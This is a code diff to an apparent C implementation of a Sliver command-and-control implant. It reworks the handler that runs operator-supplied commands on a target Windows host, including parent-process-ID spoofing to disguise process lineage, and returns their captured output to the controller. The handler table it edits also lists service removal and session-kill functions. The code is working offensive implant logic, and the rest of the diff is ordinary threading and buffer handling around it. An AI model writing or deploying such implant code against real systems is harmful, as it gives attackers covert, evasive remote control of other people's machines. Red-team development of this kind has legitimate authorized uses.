@@ -1069,44 +1069,104 @@ static int handle_service_remove(const sliver_envelope_t *req, sliver_buf_t *out
 }
 
 /* --- P2: execute -o (PPID spoofing) / chown ----------------------------- */
-static int handle_execute_windows(const sliver_envelope_t *req, sliver_buf_t *out) {
+/* ExecuteWindows runs on a worker: the same shape as the plain execute path, because a
+ * long-running command must not block the read loop (every concurrent RPC used to wait
+ * for it). Decoding happens in the worker so the copy stays cheap, and the argument
+ * buffers are per-job instead of the previous handler-level `static` array, which two
+ * concurrent requests would have shared. */
+typedef struct {
+  int64_t envelope_id;
+  uint8_t *data;
+  size_t len;
+} execw_job_t;
+
+static void execute_windows_worker(void *arg) {
+  execw_job_t *job = (execw_job_t *)arg;
+  sliver_buf_t out;
   char path[1024];
-  static char args[SLIVER_EXECW_MAX_ARGS][SLIVER_EXECW_ARG_MAX];
+  char args[SLIVER_EXECW_MAX_ARGS][SLIVER_EXECW_ARG_MAX];
   const char *argv[SLIVER_EXECW_MAX_ARGS];
   size_t argc = 0;
   int capture = 0;
   uint32_t ppid = 0;
-  sliver_buf_t so;
-  sliver_buf_t se;
   uint32_t pid = 0;
   uint32_t status = 0;
+  sliver_buf_t so;
+  sliver_buf_t se;
   size_t i;
-  int rc;
 
-  if (sliver_execute_windows_req_decode(req->data, req->data_len, path, sizeof(path), args,
-                                        SLIVER_EXECW_MAX_ARGS, &argc, &capture, &ppid) != 0) {
-    return sliver_execute_encode(out, 0, NULL, 0, NULL, 0, 0, "execute: missing path");
-  }
-  for (i = 0; i < argc; ++i) {
-    argv[i] = args[i];
-  }
+  sliver_buf_init(&out);
   sliver_buf_init(&so);
   sliver_buf_init(&se);
-  LOG_DEBUG("execute-windows: %s (args %u, ppid %u, capture %d)", path, (unsigned)argc,
-            (unsigned)ppid, capture);
-  rc = sliver_proc_exec(path, argv, argc, capture, &so, &se, &pid, &status, ppid, NULL, 0);
-  if (rc != 0) {
-    sliver_buf_free(&so);
-    sliver_buf_free(&se);
-    return sliver_execute_encode(out, 0, NULL, 0, NULL, 0, 0,
-                                 "execute: cannot start the process");
+
+  if (sliver_execute_windows_req_decode(job->data, job->len, path, sizeof(path), args,
+                                        SLIVER_EXECW_MAX_ARGS, &argc, &capture,
+                                        &ppid) != 0) {
+    (void)sliver_execute_encode(&out, 0, NULL, 0, NULL, 0, 0, "execute: missing path");
+  } else {
+    for (i = 0; i < argc; ++i) {
+      argv[i] = args[i];
+    }
+    LOG_DEBUG("execute-windows: %s (args %u, ppid %u, capture %d)", path, (unsigned)argc,
+              (unsigned)ppid, capture);
+    if (sliver_proc_exec(path, argv, argc, capture, &so, &se, &pid, &status, ppid, NULL,
+                         0) != 0) {
+      (void)sliver_execute_encode(&out, 0, NULL, 0, NULL, 0, 0,
+                                  "execute: cannot start the process");
+    } else if (sliver_rpc_reply_limit() != 0 && (so.len + se.len) > sliver_rpc_reply_limit()) {
+      /* Same budget as the plain execute path: a transport that cannot carry the
+       * reply should say so instead of timing out. */
+      char limit_err[192];
+      (void)snprintf(limit_err, sizeof(limit_err),
+                     "output too large for this transport (%u bytes, limit %u); redirect it "
+                     "to a file and download, or filter it on the target",
+                     (unsigned)(so.len + se.len), (unsigned)sliver_rpc_reply_limit());
+      LOG_WARN("execute-windows: %s", limit_err);
+      (void)sliver_execute_encode(&out, status, NULL, 0, NULL, 0, pid, limit_err);
+    } else {
+      (void)sliver_execute_encode(&out, status, so.data, so.len, se.data, se.len, pid, NULL);
+    }
   }
-  rc = sliver_execute_encode(out, status, so.data, so.len, se.data, se.len, pid, NULL);
+  if (out.len != 0 && g_rpc_send != NULL) {
+    int src = g_rpc_send(job->envelope_id, SLIVER_MSG_EXECUTE_WINDOWS, out.data, out.len);
+    LOG_DEBUG("execute-windows: response -> %d (%u bytes)", src, (unsigned)out.len);
+  }
+  sliver_buf_free(&out);
   sliver_buf_free(&so);
   sliver_buf_free(&se);
-  return rc;
+  free(job->data);
+  free(job);
 }
 
+static int handle_execute_windows_async_entry(const sliver_envelope_t *req,
+                                                sliver_buf_t *out) {
+  execw_job_t *job;
+  sliver_thread_t *thread;
+
+  if (req == NULL || req->data == NULL || req->data_len == 0) {
+    return -1;
+  }
+  job = (execw_job_t *)calloc(1, sizeof(*job));
+  if (job == NULL) {
+    return -1;
+  }
+  job->data = (uint8_t *)malloc(req->data_len);
+  if (job->data == NULL) {
+    free(job);
+    return -1;
+  }
+  memcpy(job->data, req->data, req->data_len);
+  job->len = req->data_len;
+  job->envelope_id = req->id;
+  thread = sliver_thread_create(execute_windows_worker, job);
+  if (thread == NULL) {
+    free(job->data);
+    free(job);
+    return -1;
+  }
+  sliver_thread_detach(thread);
+  return -2; /* the worker answers on the request id */
+}
 static int handle_chown(const sliver_envelope_t *req, sliver_buf_t *out) {
   char path[1024];
   char uid[256];
@@ -1570,7 +1630,8 @@ static const rpc_entry_t g_handlers[] = {
     {SLIVER_MSG_STOP_SERVICE_REQ, SLIVER_MSG_STOP_SERVICE, handle_service_stop},
     {SLIVER_MSG_REMOVE_SERVICE_REQ, SLIVER_MSG_REMOVE_SERVICE, handle_service_remove},
     {SLIVER_MSG_KILL_SESSION_REQ, 0, handle_kill_session},
-    {SLIVER_MSG_EXECUTE_WINDOWS_REQ, SLIVER_MSG_EXECUTE_WINDOWS, handle_execute_windows},
+    {SLIVER_MSG_EXECUTE_WINDOWS_REQ, SLIVER_MSG_EXECUTE_WINDOWS,
+     handle_execute_windows_async_entry},
     {SLIVER_MSG_CHOWN_REQ, SLIVER_MSG_CHOWN, handle_chown},
     {SLIVER_MSG_MEMFILES_LIST_REQ, SLIVER_MSG_LS, handle_memfiles_unsupported},
     {SLIVER_MSG_MEMFILES_ADD_REQ, SLIVER_MSG_MEMFILES_ADD, handle_memfiles_unsupported},
